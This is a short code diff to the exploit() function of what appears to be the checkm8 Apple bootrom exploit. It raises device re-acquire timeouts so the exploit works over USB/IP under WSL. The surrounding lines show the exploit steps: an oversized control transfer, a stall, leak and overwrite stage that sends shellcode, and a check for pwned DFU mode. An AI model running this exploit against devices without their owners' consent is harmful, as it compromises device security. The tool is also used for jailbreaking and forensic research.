@@ -492,7 +492,9 @@ def exploit():
   dfu.usb_reset(device)
   dfu.release_device(device)
 
-  device = dfu.acquire_device()
+  # Over USB/IP (WSL), re-enumeration after usb_reset races the usbip re-attach;
+  # 5s is too tight. 30s gives the host watcher time to re-attach the device.
+  device = dfu.acquire_device(timeout=30)
   device.serial_number
   libusb1_async_ctrl_transfer(device, 0x21, 1, 0, 0, b'A' * 0x800, 0.0001)
   libusb1_no_error_ctrl_transfer(device, 0x21, 4, 0, 0, 0, 0)
@@ -500,7 +502,7 @@ def exploit():
 
   time.sleep(0.5)
 
-  device = dfu.acquire_device()
+  device = dfu.acquire_device(timeout=30)
   log_ts('Stage 4/6: Sending stall, 1 leak, overwrite, and shellcode payload...')
   usb_req_stall(device)
   if config.large_leak is not None:
@@ -517,7 +519,7 @@ def exploit():
   dfu.usb_reset(device)
   dfu.release_device(device)
 
-  device = dfu.acquire_device()
+  device = dfu.acquire_device(timeout=30)
   if 'PWND:[checkm8]' not in device.serial_number:
     print('ERROR: Exploit failed. Device did not enter pwned DFU Mode.')
     sys.exit(1)
